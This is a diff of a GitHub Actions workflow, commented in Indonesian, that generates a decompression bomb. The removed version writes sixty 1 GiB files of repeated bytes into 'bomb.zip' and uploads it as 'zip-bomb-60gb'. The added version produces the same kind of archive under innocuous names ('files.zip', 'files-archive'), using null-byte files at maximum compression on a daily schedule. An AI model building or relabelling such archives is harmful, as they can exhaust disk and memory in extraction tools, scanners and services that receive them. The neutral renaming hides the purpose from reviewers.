@@ -1,20 +1,39 @@
 
-name: Build 60GB Zip
+name: Generate Files and Zip
+
+# ============================================================
+# KONFIGURASI — ubah nilai di sini sesuai kebutuhan
+# ============================================================
+env:
+  # Jumlah file yang akan dibuat (1..N)
+  FILE_COUNT: "10"
+  # Ukuran tiap file dalam MB (contoh: 1024 = 1GB)
+  # File 1 & 2 akan memakai ukuran ini, file lain pakai FILE_SIZE_OTHER_MB
+  FILE_SIZE_FIRST_TWO_MB: "1024"
+  # Ukuran file ke-3 sampai ke-N dalam MB
+  FILE_SIZE_OTHER_MB: "1024"
+  # Nama folder output zip
+  ZIP_NAME: "files.zip"
+  # Level kompresi: 0-9 (9 = maksimal)
+  ZIP_LEVEL: "9"
+  # Nama artefak GitHub
+  ARTIFACT_NAME: "files-archive"
 
 on:
-  workflow_dispatch:
-    inputs:
-      commit_to_repo:
-        description: 'Commit hasil ke branch artifacts (true/false)'
-        required: false
-        default: 'false'
   push:
-    branches: [main]
+    branches: [ main, master ]
+  workflow_dispatch:
+  schedule:
+    # auto-run setiap hari jam 00:00 UTC — hapus jika tidak perlu
+    - cron: "0 0 * * *"
+
+permissions:
+  contents: read
 
 jobs:
   build:
     runs-on: ubuntu-latest
-    timeout-minutes: 360
+    timeout-minutes: 120
 
     steps:
       - name: Checkout
@@ -23,50 +42,48 @@ jobs:
       - name: Setup Python
         uses: actions/setup-python@v5
         with:
-          python-version: '3.12'
+          python-version: "3.12"
 
-      - name: Free disk space
+      - name: Generate null-byte files
+        shell: bash
         run: |
-          sudo rm -rf /usr/share/dotnet /usr/local/lib/android /opt/ghc /opt/hostedtoolcache/CodeQL
-          sudo docker image prune -af || true
-          df -h
+          set -euo pipefail
+          N="${FILE_COUNT}"
+          BIG_MB="${FILE_SIZE_FIRST_TWO_MB}"
+          SMALL_MB="${FILE_SIZE_OTHER_MB}"
+          mkdir -p out
 
-      - name: Generate files and zip
+          for i in $(seq 1 "$N"); do
+            if [ "$i" -le 2 ]; then
+              SIZE_MB="$BIG_MB"
+            else
+              SIZE_MB="$SMALL_MB"
+            fi
+            BYTES=$(( SIZE_MB * 1024 * 1024 ))
+            echo ">> Membuat out/${i}.txt (${SIZE_MB} MB / ${BYTES} bytes, isi: 0x00)"
+            # tulis byte null 0x00 sebesar BYTES
+            head -c "$BYTES" /dev/zero > "out/${i}.txt"
+            ls -lh "out/${i}.txt"
+          done
+
+          echo ">> Total sebelum kompresi:"
+          du -sh out
+
+      - name: Zip dengan kompresi maksimal
+        shell: bash
         run: |
-          python - <<'PY'
-          import os, zipfile
-
-          CHUNK = 1024 * 1024          # 1 MiB write buffer
-          FILE_SIZE = 1024 * 1024 * 1024  # 1 GiB per txt
-          COUNT = 60
-
-          pattern = b"A" * CHUNK  # highly compressible payload
-
-          with zipfile.ZipFile("bomb.zip", "w",
-                               compression=zipfile.ZIP_DEFLATED,
-                               compresslevel=9,
-                               allowZip64=True) as zf:
-              for i in range(1, COUNT + 1):
-                  name = f"{i}.txt"
-                  with zf.open(zipfile.ZipInfo(name), "w", force_zip64=True) as dst:
-                      remaining = FILE_SIZE
-                      while remaining > 0:
-                          n = CHUNK if remaining >= CHUNK else remaining
-                          dst.write(pattern[:n])
-                          remaining -= n
-                  print(f"[+] wrote {name} (uncompressed 1 GiB)")
-          print(f"[+] archive size: {os.path.getsize('bomb.zip')} bytes")
-          PY
-
-      - name: Show sizes
-        run: |
-          ls -lh bomb.zip
-          df -h
+          set -euo pipefail
+          # -9 = kompresi tertinggi (deflate), -r rekursif
+          zip -"${ZIP_LEVEL}" -r "${ZIP_NAME}" out/
+          echo ">> Hasil zip:"
+          ls -lh "${ZIP_NAME}"
+          echo ">> Isi zip:"
+          unzip -l "${ZIP_NAME}"
 
       - name: Upload artifact
         uses: actions/upload-artifact@v4
         with:
-          name: zip-bomb-60gb
-          path: bomb.zip
-          compression-level: 0
-          retention-days: 1
+          name: ${{ env.ARTIFACT_NAME }}
+          path: ${{ env.ZIP_NAME }}
+          retention-days: 7
+          compression-level: 0   # sudah dikompres oleh zip, jangan dobel
